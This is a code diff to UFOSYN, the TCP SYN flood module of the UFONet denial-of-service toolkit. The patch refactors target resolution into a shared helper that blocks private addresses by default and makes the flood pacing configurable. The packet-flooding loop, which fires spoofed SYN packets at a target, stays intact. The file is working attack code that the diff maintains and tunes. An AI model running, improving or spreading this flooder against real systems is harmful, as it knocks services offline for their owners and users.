@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 from core._target import target_host_port
 import sys, random, socket, time
 from urllib.parse import urlparse
@@ -30,7 +31,8 @@ def randInt():
     x = random.randint(1,65535) # TCP ports
     return x	
 
-def synize(ip, port, rounds):
+def synize(ip, port, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     n=0
     try:
         for x in range (0,int(rounds)):
@@ -54,30 +56,20 @@ def synize(ip, port, rounds):
             try:
                 send(IP_p/TCP_l, verbose=0)
                 print("[Info] [AI] [UFOSYN] Firing 'quantum hook' ["+str(n)+"] -> [FLOODING!]")
-                time.sleep(1) # sleep time required for balanced sucess
+                cfg.pace(default=1.0)
             except Exception:
                 print("[Error] [AI] [UFOSYN] Failed to engage with 'quantum hook' ["+str(n)+"]")
     except Exception:
         print("[Error] [AI] [UFOSYN] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class UFOSYN(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] TCP SYN Flooder (UFOSYN) is ready to fire: [" , rounds, "quantum hooks ]")
         target, port = target_host_port(target)
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            try:
-                import dns.resolver
-                r = dns.resolver.Resolver()
-                from core._dns_pool import random_resolvers; r.nameservers = random_resolvers(2)
-                url = urlparse(target)
-                a = r.resolve(url.netloc, "A") # A record
-                for rd in a:
-                    ip = str(rd)
-            except Exception:
-                ip = target
-        if ip == "127.0.0.1" or ip == "localhost":
-            print("[Info] [AI] [UFOSYN] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [UFOSYN] " + str(_gate))
             return
-        synize(ip, port, rounds) # attack with UFOSYN using threading
+        synize(ip, port, rounds, cfg) # attack with UFOSYN using threading
